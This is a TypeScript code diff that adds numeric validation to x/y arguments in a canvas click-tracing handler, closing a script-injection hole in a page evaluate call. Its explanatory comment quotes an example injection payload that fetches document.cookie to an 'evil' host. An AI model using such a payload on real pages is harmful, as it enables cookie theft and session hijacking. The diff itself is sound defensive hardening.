@@ -10,6 +10,7 @@ import type {
   EvidenceStore,
 } from '@server/domains/canvas/dependencies';
 import type { CanvasTraceResult } from '@server/domains/canvas/types';
+import { ToolError } from '@errors/ToolError';
 
 interface DispatchResult {
   domEventChain: string[];
@@ -31,14 +32,32 @@ interface EventBreakpointManagerLike {
 
 type ClickCapablePageController = Partial<Pick<PageController, 'click'>>;
 
+/**
+ * Reject anything that is not a finite number before it reaches a script string.
+ *
+ * Why: `x`/`y` are interpolated bare into the script passed to
+ * `pageController.evaluate(...)` (hit-testing and offset math below), which runs
+ * with full page privileges. Without this check a caller-supplied string such as
+ * `0); fetch('//evil/'+document.cookie); //` would be executed in the page.
+ * A runtime type check at this boundary is unambiguous, and every script string
+ * is built downstream from these already-validated numbers.
+ */
+function requireFiniteNumber(args: Record<string, unknown>, key: string): number {
+  const value = args[key];
+  if (typeof value !== 'number' || !Number.isFinite(value)) {
+    throw new ToolError('VALIDATION', `Invalid ${key}: expected a finite number.`);
+  }
+  return value;
+}
+
 export async function handleTraceClick(
   pageController: PageController,
   debuggerManager: DebuggerManager,
   evidenceStore: EvidenceStore,
   args: Record<string, unknown>,
 ): Promise<CanvasTraceResult> {
-  const x = args['x'] as number;
-  const y = args['y'] as number;
+  const x = requireFiniteNumber(args, 'x');
+  const y = requireFiniteNumber(args, 'y');
   const canvasId = args['canvasId'] as string | undefined;
   const maxFrames = (args['maxFrames'] as number | undefined) ?? 50;
   const breakpointType = (args['breakpointType'] as string | undefined) ?? 'click';
